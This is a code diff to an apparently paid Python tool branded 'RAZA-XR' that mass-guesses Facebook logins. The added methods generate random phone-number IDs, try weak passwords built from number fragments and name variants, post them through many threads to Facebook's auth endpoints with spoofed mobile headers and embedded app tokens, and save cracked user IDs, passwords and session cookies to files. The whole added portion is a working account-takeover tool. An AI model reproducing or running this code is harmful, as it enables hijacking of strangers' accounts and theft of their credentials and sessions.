@@ -44,10 +44,10 @@ logo = (f"""
                          
 {W}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 {vb} DEVELOPER {vcv} Lammi M {G}{W}
-{vb} Whatsapp {vcv} +8801924599795{G}{W}
+{vb} Whatsapp {vcv} 01966737564{G}{W}
 {vb} FEATURES {vcv} RANDOM{G}〤{W}FILE{G}〤{W}OLD Working 
 {vb} STATUS {vcv} Paid {G}{W}
-{vb} VERSION {vcv} 3.1 {G}{W}
+{vb} VERSION {vcv} 3.0 {G}{W}
 {W}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━""")
 #-_-_-_-_-_-_-_-<-SELF->-_-_-_-_-_-_-_-#
 class _G_i_F_t_:
@@ -445,4 +445,452 @@ class _G_i_F_t_:
                 ln = fn
             
             for pw in passlist:
-                pas 
+                pas = pw.replace('first', fn.lower()).replace('First', fn).replace('last', ln.lower()).replace('Last', ln).replace('Name', names).replace('name', names.lower())
+                
+                # Updated Data
+                data = {
+                    'adid': str(uuid.uuid4()),
+                    'format': 'json',
+                    'device_id': str(uuid.uuid4()),
+                    'cpl': 'true',
+                    'family_device_id': str(uuid.uuid4()),
+                    'credentials_type': 'device_based_login_password',
+                    'error_detail_type': 'button_with_disabled',
+                    'source': 'device_based_login',
+                    'email': ids,
+                    'password': pas,
+                    'access_token': '350685531728|62f8ce9f74b12f84c123cc23437a4a32',
+                    'generate_session_cookies': '1',
+                    'meta_inf_fbmeta': '',
+                    'advertiser_id': str(uuid.uuid4()),
+                    'currently_logged_in_userid': '0',
+                    'locale': random.choice(['en_US', 'en_GB', 'bn_BD']),
+                    'client_country_code': random.choice(['US', 'GB', 'BD']),
+                    'method': 'auth.login',
+                    'fb_api_req_friendly_name': 'authenticate',
+                    'fb_api_caller_class': 'com.facebook.account.login.protocol.Fb4aAuthHandler',
+                    'api_key': '882a8490361da98702bf97a021ddc14d'
+                }
+                
+                # Updated Headers
+                headers = {
+                    'User-Agent': self._U_A_(),
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                    'Host': 'graph.facebook.com',
+                    'X-FB-Net-HNI': str(random.randint(20000, 40000)),
+                    'X-FB-SIM-HNI': str(random.randint(20000, 40000)),
+                    'X-FB-Connection-Type': random.choice(['MOBILE.LTE', 'WIFI', 'CELL.3G']),
+                    'X-Tigon-Is-Retry': 'False',
+                    'x-fb-session-id': f"nid=jiZ+yNNBgbwC;pid=Main;tid=132;nc=1;fc=0;bc=0;cid={uuid.uuid4().hex}",
+                    'x-fb-device-group': '5120',
+                    'X-FB-Friendly-Name': 'ViewerReactionsMutation',
+                    'X-FB-Request-Analytics-Tags': 'graphservice',
+                    'X-FB-HTTP-Engine': 'Liger',
+                    'X-FB-Client-IP': 'True',
+                    'X-FB-Server-Cluster': 'True',
+                    'x-fb-connection-token': uuid.uuid4().hex,
+                    'Accept-Encoding': 'gzip, deflate',
+                    'Connection': 'keep-alive'
+                }
+                
+                url = 'https://api.facebook.com/auth/login'
+                po = requests.post(url, data=data, headers=headers).json()
+                
+                if "session_key" in po:
+                    uid = str(po['uid'])
+                    cookies = ";".join(i["name"]+"="+i["value"] for i in po["session_cookies"])
+                    print(f"\r\r{vb}{G}/{W}>{B}RAZA-XR-OK💛{W}< {vcv}{B} "+uid+f"{G} / {B}"+pas+"\033[1;97m")
+                    print(f"{vb}{G}/{W}>{B}Cookies-X💥{W}< {vcv}{P} "+cookies)
+                    linex()
+                    open('/sdcard/RAZA-XR-FILE-M3-OK.txt','a').write(uid+'/'+pas+'/'+cookies+'\n')
+                    self.oks.append(uid)
+                    break
+                elif 'www.facebook.com' in po.get('error', {}).get('message', ''):
+                    uid = str(po['error']['error_data']['uid'])
+                    print(f"\r\r{vb}{G}/{W}>{Y}RAZA-XR-CP💔{W}< {vcv}{Y} "+uid+f"{G} / {Y}"+pas+"\033[1;97m")
+                    linex()
+                    open('/sdcard/RAZA-XR-FILE-M3-CP.txt','a').write(uid+'/'+pas+'\n')
+                    self.cps.append(uid)
+                    break
+                else:
+                    continue
+            self.loop += 1
+        except Exception as e:
+            pass
+#-_-_-_-_-_-_-_-<-RANDOM-MENU->-_-_-_-_-_-_-_-#
+    def _R_a_N_d_O_m_(self):
+        clear()
+        _r_A_n_S_i_M_ = input(f"{vbv} INPUT SIM CODE {vcv} ")
+        clear()
+        _r_A_n_L_i_M_i_T_ = int(input(f"{vbv} INPUT LIMIT {vcv} "))
+        clear()
+        print(f"{vb1} METHOD 1-GRAPH")
+        print(f"{vb2} METHOD 2-B-GRAPH")
+        print(f"{vb3} METHOD 3-API")
+        print(f"{vb4} ALL METHODS")
+        linex()
+        _r_A_n_M_e_T_h_O_d_ = input(f"{vbv} INPUT METHOD {vcv} ")
+        
+        self.gen = []
+        for x in range(_r_A_n_L_i_M_i_T_):
+            nmp = ''.join(random.choice(string.digits) for _ in range(8))
+            self.gen.append(nmp)
+        
+        with ThreadPool(max_workers=50) as __RA__:
+            clear()
+            print(f"{vb} SIM CODE  {vcv} {_r_A_n_S_i_M_}")
+            print(f"{vb} TOTAL IDS {vcv} {_r_A_n_L_i_M_i_T_}")
+            print(f"{vb} IF NO RESULT TURN ON{G}/{W}OFF APN MODE EVERY 5 MIN")
+            linex()
+            
+            for love in self.gen:
+                ids = _r_A_n_S_i_M_ + love
+                passlist = [ids, ids[:8], ids[:7], ids[:6], love, love[1:], love[2:]]
+                if _r_A_n_M_e_T_h_O_d_ == "1":
+                    __RA__.submit(self._M_1_, ids, passlist)
+                elif _r_A_n_M_e_T_h_O_d_ == "2":
+                    __RA__.submit(self._M_2_, ids, passlist)
+                elif _r_A_n_M_e_T_h_O_d_ == "3":
+                    __RA__.submit(self._M_3_, ids, passlist)
+                elif _r_A_n_M_e_T_h_O_d_ == "4":
+                    __RA__.submit(self._M_1_, ids, passlist)
+                    __RA__.submit(self._M_2_, ids, passlist)
+                    __RA__.submit(self._M_3_, ids, passlist)
+                else:
+                    __RA__.submit(self._M_1_, ids, passlist)
+        
+        self._S_h_O_w_R_e_S_u_l_t_()
+#-_-_-_-_-_-_-_-<-RANDOM-M1->-_-_-_-_-_-_-_-#
+    def _M_1_(self, ids, passlist):
+        """Random Method 1: graph.facebook.com"""
+        try:
+            coloor = random.choice(["\x1b[38;5;1m","\x1b[38;5;2m","\x1b[38;5;3m","\x1b[38;5;4m","\x1b[38;5;5m","\x1b[38;5;6m","\x1b[38;5;7m","\x1b[38;5;8m","\x1b[38;5;9m","\x1b[38;5;10m"])
+            sys.stdout.write(f"\r\r{vb}{G}/{W}>{coloor}LXR-R1{W}<{G}/{W}>{coloor}{self.loop}{W}<{G}/{W}>{B}{len(self.oks)}{W}<{G}/{W}>{Y}{len(self.cps)}{W}< ")
+            sys.stdout.flush()
+            
+            for pas in passlist:
+                data = {
+                    'adid': str(uuid.uuid4()),
+                    'format': 'json',
+                    'device_id': str(uuid.uuid4()),
+                    'email': ids,
+                    'password': pas,
+                    'generate_analytics_claims': '1',
+                    'community_id': '',
+                    'cpl': 'true',
+                    'try_num': '1',
+                    'family_device_id': str(uuid.uuid4()),
+                    'credentials_type': 'password',
+                    'source': 'login',
+                    'error_detail_type': 'button_with_disabled',
+                    'enroll_misauth': 'false',
+                    'generate_session_cookies': '1',
+                    'generate_machine_id': '1',
+                    'currently_logged_in_userid': '0',
+                    'locale': random.choice(['en_US', 'en_GB', 'bn_BD']),
+                    'client_country_code': random.choice(['US', 'GB', 'BD']),
+                    'fb_api_req_friendly_name': 'authenticate',
+                    'api_key': '882a8490361da98702bf97a021ddc14d',
+                    'access_token': '350685531728|62f8ce9f74b12f84c123cc23437a4a32'
+                }
+                
+                headers = {
+                    'User-Agent': self._U_A_Mobile_(),
+                    'Accept-Encoding': 'gzip, deflate',
+                    'Connection': 'keep-alive',
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                    'Host': 'graph.facebook.com',
+                    'X-FB-Net-HNI': str(random.randint(20000, 40000)),
+                    'X-FB-SIM-HNI': str(random.randint(20000, 40000)),
+                    'Authorization': 'OAuth 350685531728|62f8ce9f74b12f84c123cc23437a4a32',
+                    'X-FB-Connection-Type': random.choice(['MOBILE.LTE', 'WIFI']),
+                    'X-Tigon-Is-Retry': 'False',
+                    'x-fb-session-id': f"nid=jiZ+yNNBgbwC;pid=Main;tid=132;nc=1;fc=0;bc=0;cid={uuid.uuid4().hex}",
+                    'x-fb-device-group': '5120',
+                    'X-FB-Friendly-Name': 'ViewerReactionsMutation',
+                    'X-FB-Request-Analytics-Tags': 'graphservice',
+                    'X-FB-HTTP-Engine': 'Liger'
+                }
+                
+                url = 'https://graph.facebook.com/auth/login'
+                po = requests.post(url, data=data, headers=headers).json()
+                
+                if "session_key" in po:
+                    uid = str(po['uid'])
+                    cookies = ";".join(i["name"]+"="+i["value"] for i in po["session_cookies"])
+                    print(f"\r\r{vb}{G}/{W}>{B}RAZA-XR-OK💛{W}< {vcv}{B} "+uid+f"{G} / {B}"+pas+"\033[1;97m")
+                    print(f"{vb}{G}/{W}>{B}Cookies-X💥{W}< {vcv}{P} "+cookies)
+                    linex()
+                    open('/sdcard/RAZA-XR-RANDOM-M1-OK.txt','a').write(uid+'/'+pas+'/'+cookies+'\n')
+                    self.oks.append(uid)
+                    break
+                elif 'www.facebook.com' in po.get('error', {}).get('message', ''):
+                    uid = str(po['error']['error_data']['uid'])
+                    print(f"\r\r{vb}{G}/{W}>{Y}RAZA-XR-CP💔{W}< {vcv}{Y} "+uid+f"{G} / {Y}"+pas+"\033[1;97m")
+                    linex()
+                    open('/sdcard/RAZA-XR-RANDOM-M1-CP.txt','a').write(uid+'/'+pas+'\n')
+                    self.cps.append(uid)
+                    break
+                else:
+                    continue
+            self.loop += 1
+        except Exception as e:
+            pass
+#-_-_-_-_-_-_-_-<-RANDOM-M2->-_-_-_-_-_-_-_-#
+    def _M_2_(self, ids, passlist):
+        """Random Method 2: b-graph.facebook.com"""
+        try:
+            coloor = random.choice(["\x1b[38;5;1m","\x1b[38;5;2m","\x1b[38;5;3m","\x1b[38;5;4m","\x1b[38;5;5m","\x1b[38;5;6m","\x1b[38;5;7m","\x1b[38;5;8m","\x1b[38;5;9m","\x1b[38;5;10m"])
+            sys.stdout.write(f"\r\r{vb}{G}/{W}>{coloor}RAZA-XR-R2{W}<{G}/{W}>{coloor}{self.loop}{W}<{G}/{W}>{B}{len(self.oks)}{W}<{G}/{W}>{Y}{len(self.cps)}{W}< ")
+            sys.stdout.flush()
+            
+            for pas in passlist:
+                data = {
+                    'adid': str(uuid.uuid4()),
+                    'format': 'json',
+                    'device_id': str(uuid.uuid4()),
+                    'email': ids,
+                    'password': pas,
+                    'generate_analytics_claims': '1',
+                    'community_id': '',
+                    'cpl': 'true',
+                    'try_num': '1',
+                    'family_device_id': str(uuid.uuid4()),
+                    'credentials_type': 'password',
+                    'source': 'login',
+                    'error_detail_type': 'button_with_disabled',
+                    'enroll_misauth': 'false',
+                    'generate_session_cookies': '1',
+                    'generate_machine_id': '1',
+                    'currently_logged_in_userid': '0',
+                    'locale': random.choice(['en_US', 'en_GB', 'bn_BD']),
+                    'client_country_code': random.choice(['US', 'GB', 'BD']),
+                    'fb_api_req_friendly_name': 'authenticate'
+                }
+                
+                headers = {
+                    'User-Agent': self._U_A_Mobile_(),
+                    'Accept-Encoding': 'gzip, deflate',
+                    'Accept': '*/*',
+                    'Connection': 'keep-alive',
+                    'Authorization': 'OAuth 350685531728|62f8ce9f74b12f84c123cc23437a4a32',
+                    'X-FB-Friendly-Name': 'authenticate',
+                    'X-FB-Connection-Bandwidth': str(random.randint(20000, 40000)),
+                    'X-FB-Net-HNI': str(random.randint(20000, 40000)),
+                    'X-FB-SIM-HNI': str(random.randint(20000, 40000)),
+                    'X-FB-Connection-Type': 'unknown',
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                    'X-FB-HTTP-Engine': 'Liger'
+                }
+                
+                url = 'https://b-graph.facebook.com/auth/login'
+                po = requests.post(url, data=data, headers=headers).json()
+                
+                if "session_key" in po:
+                    uid = str(po['uid'])
+                    cookies = ";".join(i["name"]+"="+i["value"] for i in po["session_cookies"])
+                    print(f"\r\r{vb}{G}/{W}>{B}RAZA-XR-OK💛{W}< {vcv}{B} "+uid+f"{G} / {B}"+pas+"\033[1;97m")
+                    print(f"{vb}{G}/{W}>{B}Cookies-X💥{W}< {vcv}{P} "+cookies)
+                    linex()
+                    open('/sdcard/RAZA-XR-RANDOM-M2-OK.txt','a').write(uid+'/'+pas+'/'+cookies+'\n')
+                    self.oks.append(uid)
+                    break
+                elif 'www.facebook.com' in po.get('error', {}).get('message', ''):
+                    uid = str(po['error']['error_data']['uid'])
+                    print(f"\r\r{vb}{G}/{W}>{Y}RAZA-XR-CP💔{W}< {vcv}{Y} "+uid+f"{G} / {Y}"+pas+"\033[1;97m")
+                    linex()
+                    open('/sdcard/RAZA-XR-RANDOM-M2-CP.txt','a').write(uid+'/'+pas+'\n')
+                    self.cps.append(uid)
+                    break
+                else:
+                    continue
+            self.loop += 1
+        except Exception as e:
+            pass
+#-_-_-_-_-_-_-_-<-RANDOM-M3->-_-_-_-_-_-_-_-#
+    def _M_3_(self, ids, passlist):
+        """Random Method 3: api.facebook.com"""
+        try:
+            coloor = random.choice(["\x1b[38;5;1m","\x1b[38;5;2m","\x1b[38;5;3m","\x1b[38;5;4m","\x1b[38;5;5m","\x1b[38;5;6m","\x1b[38;5;7m","\x1b[38;5;8m","\x1b[38;5;9m","\x1b[38;5;10m"])
+            sys.stdout.write(f"\r\r{vb}{G}/{W}>{coloor}RAZA-XR-R3{W}<{G}/{W}>{coloor}{self.loop}{W}<{G}/{W}>{B}{len(self.oks)}{W}<{G}/{W}>{Y}{len(self.cps)}{W}< ")
+            sys.stdout.flush()
+            
+            for pas in passlist:
+                data = {
+                    'adid': str(uuid.uuid4()),
+                    'format': 'json',
+                    'device_id': str(uuid.uuid4()),
+                    'email': ids,
+                    'password': pas,
+                    'generate_analytics_claims': '1',
+                    'community_id': '',
+                    'cpl': 'true',
+                    'try_num': '1',
+                    'family_device_id': str(uuid.uuid4()),
+                    'credentials_type': 'password',
+                    'source': 'login',
+                    'error_detail_type': 'button_with_disabled',
+                    'enroll_misauth': 'false',
+                    'generate_session_cookies': '1',
+                    'generate_machine_id': '1',
+                    'currently_logged_in_userid': '0',
+                    'locale': random.choice(['en_US', 'en_GB', 'bn_BD']),
+                    'client_country_code': random.choice(['US', 'GB', 'BD']),
+                    'fb_api_req_friendly_name': 'authenticate',
+                    'api_key': '882a8490361da98702bf97a021ddc14d',
+                    'access_token': '350685531728|62f8ce9f74b12f84c123cc23437a4a32'
+                }
+                
+                headers = {
+                    'User-Agent': self._U_A_Mobile_(),
+                    'Accept-Encoding': 'gzip, deflate',
+                    'Connection': 'keep-alive',
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                    'Host': 'graph.facebook.com',
+                    'X-FB-Net-HNI': str(random.randint(20000, 40000)),
+                    'X-FB-SIM-HNI': str(random.randint(20000, 40000)),
+                    'Authorization': 'OAuth 350685531728|62f8ce9f74b12f84c123cc23437a4a32',
+                    'X-FB-Connection-Type': random.choice(['MOBILE.LTE', 'WIFI']),
+                    'X-Tigon-Is-Retry': 'False',
+                    'x-fb-session-id': f"nid=jiZ+yNNBgbwC;pid=Main;tid=132;nc=1;fc=0;bc=0;cid={uuid.uuid4().hex}",
+                    'x-fb-device-group': '5120',
+                    'X-FB-Friendly-Name': 'ViewerReactionsMutation',
+                    'X-FB-Request-Analytics-Tags': 'graphservice',
+                    'X-FB-HTTP-Engine': 'Liger'
+                }
+                
+                url = 'https://api.facebook.com/auth/login'
+                po = requests.post(url, data=data, headers=headers).json()
+                
+                if "session_key" in po:
+                    uid = str(po['uid'])
+                    cookies = ";".join(i["name"]+"="+i["value"] for i in po["session_cookies"])
+                    print(f"\r\r{vb}{G}/{W}>{B}RAZA-XR-OK💛{W}< {vcv}{B} "+uid+f"{G} / {B}"+pas+"\033[1;97m")
+                    print(f"{vb}{G}/{W}>{B}Cookies-X💥{W}< {vcv}{P} "+cookies)
+                    linex()
+                    open('/sdcard/RAZA-XR-RANDOM-M3-OK.txt','a').write(uid+'/'+pas+'/'+cookies+'\n')
+                    self.oks.append(uid)
+                    break
+                elif 'www.facebook.com' in po.get('error', {}).get('message', ''):
+                    uid = str(po['error']['error_data']['uid'])
+                    print(f"\r\r{vb}{G}/{W}>{Y}RAZA-XR-CP💔{W}< {vcv}{Y} "+uid+f"{G} / {Y}"+pas+"\033[1;97m")
+                    linex()
+                    open('/sdcard/RAZA-XR-RANDOM-M3-CP.txt','a').write(uid+'/'+pas+'\n')
+                    self.cps.append(uid)
+                    break
+                else:
+                    continue
+            self.loop += 1
+        except Exception as e:
+            pass
+#-_-_-_-_-_-_-_-<-OLD-MENU->-_-_-_-_-_-_-_-#
+    def _O_i_D_(self):
+        clear()
+        _o_L_d_L_i_M_i_T_ = int(input(f"{vbv} INPUT LIMIT {vcv} "))
+        _Y_e_A_r_ = '1000009'
+        
+        self.gen = []
+        for i in range(_o_L_d_L_i_M_i_T_):
+            nmp = str(random.choice(range(10000000, 19999999)))
+            self.gen.append(nmp)
+        
+        with ThreadPool(max_workers=20) as __OL__:
+            clear()
+            print(f"{vb} TOTAL IDS {vcv} {_o_L_d_L_i_M_i_T_}")
+            print(f"{vb} IF NO RESULT TURN ON{G}/{W}OFF APN MODE EVERY 5 MIN")
+            linex()
+            
+            for love in self.gen:
+                ids = _Y_e_A_r_ + love
+                __OL__.submit(self._O_l_D_, ids)
+        
+        self._S_h_O_w_R_e_S_u_l_t_()
+#-_-_-_-_-_-_-_-<-OLD-M->-_-_-_-_-_-_-_-#
+    def _O_l_D_(self, ids):
+        try:
+            coloor = random.choice(["\x1b[38;5;1m","\x1b[38;5;2m","\x1b[38;5;3m","\x1b[38;5;4m","\x1b[38;5;5m","\x1b[38;5;6m","\x1b[38;5;7m","\x1b[38;5;8m","\x1b[38;5;9m","\x1b[38;5;10m"])
+            sys.stdout.write(f"\r\r{vb}{G}/{W}>{coloor}RAZA-XR{W}<{G}/{W}>{coloor}{self.loop}{W}<{G}/{W}>{B}{len(self.oks)}{W}<{G}/{W}>{Y}{len(self.cps)}{W}< ")
+            sys.stdout.flush()
+            check_url = f'https://graph.facebook.com/{ids}/picture?type=normal'
+            check_resp = requests.get(check_url, timeout=7).text
+            if 'Photoshop' in check_resp:
+                #for pas in ["123456","1234567","12345678","123456789","123123","143143","000000","12341234","1234567890","121212"]:
+                for pas in ["123456","123456789","12345678"]:
+                
+                    data = {
+                        'adid': str(uuid.uuid4()),
+                        'format': 'json',
+                        'device_id': str(uuid.uuid4()),
+                        'cpl': 'true',
+                        'family_device_id': str(uuid.uuid4()),
+                        'credentials_type': 'device_based_login_password',
+                        'error_detail_type': 'button_with_disabled',
+                        'source': 'device_based_login',
+                        'email': ids,
+                        'password': pas,
+                        'access_token': '350685531728|62f8ce9f74b12f84c123cc23437a4a32',
+                        'generate_session_cookies': '1',
+                        'meta_inf_fbmeta': '',
+                        'advertiser_id': str(uuid.uuid4()),
+                        'currently_logged_in_userid': '0',
+                        'locale': random.choice(['en_US', 'en_GB', 'bn_BD']),
+                        'client_country_code': random.choice(['US', 'GB', 'BD']),
+                        'method': 'auth.login',
+                        'fb_api_req_friendly_name': 'authenticate',
+                        'fb_api_caller_class': 'com.facebook.account.login.protocol.Fb4aAuthHandler',
+                        'api_key': '882a8490361da98702bf97a021ddc14d'
+                    }
+                    
+                    headers = {
+                        'User-Agent': self._U_A_Web_(),
+                        'Content-Type': 'application/x-www-form-urlencoded',
+                        'Host': 'graph.facebook.com',
+                        'X-FB-Net-HNI': str(random.randint(20000, 40000)),
+                        'X-FB-SIM-HNI': str(random.randint(20000, 40000)),
+                        'X-FB-Connection-Type': random.choice(['MOBILE.LTE', 'WIFI']),
+                        'X-Tigon-Is-Retry': 'False',
+                        'x-fb-session-id': f"nid=jiZ+yNNBgbwC;pid=Main;tid=132;nc=1;fc=0;bc=0;cid={uuid.uuid4().hex}",
+                        'x-fb-device-group': '5120',
+                        'X-FB-Friendly-Name': 'ViewerReactionsMutation',
+                        'X-FB-Request-Analytics-Tags': 'graphservice',
+                        'X-FB-HTTP-Engine': 'Liger',
+                        'X-FB-Client-IP': 'True',
+                        'X-FB-Server-Cluster': 'True',
+                        'x-fb-connection-token': uuid.uuid4().hex,
+                        'Accept-Encoding': 'gzip, deflate',
+                        'Connection': 'keep-alive'
+                    }
+                    
+                    url = "https://b-graph.facebook.com/auth/login"
+                    po = requests.post(url, data=data, headers=headers).json()
+                    
+                    if "session_key" in po:
+                        print(f"\r\r{vb}{G}/{W}>{B}RAZA-XR-OK💛{W}< {vcv}{B} {ids}{G} / {B}{pas} \033[1;97m")
+                        open('/sdcard/RAZA-XR-OLD-OK.txt','a').write(ids+'/'+pas+'\n')
+                        self.oks.append(ids)
+                        break
+                    elif 'www.facebook.com' in po.get('error', {}).get('message', ''):
+                        print(f"\r\r{vb}{G}/{W}>{B}RAZA-XR-OK💛{W}< {vcv}{B} {ids}{G} / {B}{pas} \033[1;97m")
+                        open('/sdcard/RAZA-XR-OLD-OK.txt','a').write(ids+'/'+pas+'\n')
+                        self.oks.append(ids)
+                        break
+                    else:
+                        continue
+                self.loop += 1
+            else:pass
+        except Exception as e:
+            pass
+#-_-_-_-_-_-_-_-<-SHOW-RESULT->-_-_-_-_-_-_-_-#
+    def _S_h_O_w_R_e_S_u_l_t_(self):
+        print("\033[1;37m")
+        linex()
+        print(f"{vb} THE PROCESS HAS COMPLETED...!")
+        print(f"{vb} TOTAL OK/CP {vcv}{B} "+str(len(self.oks))+f"{G}/{Y}"+str(len(self.cps)))
+        linex()
+        print(f"{vb} THANKS FOR USING.....! ")
+        input(f"{vbv} PRESS ENTER TO BACK {vcv} ")
+        self._M_e_N_u_()
+#-_-_-_-_-_-_-_-<-END-CALL->-_-_-_-_-_-_-_-#
+if __name__ == "__main__":
+    _G_i_F_t_()._M_e_N_u_()
+#-_-_-_-_-_-_-_-<-END->-_-_-_-_-_-_-_-#
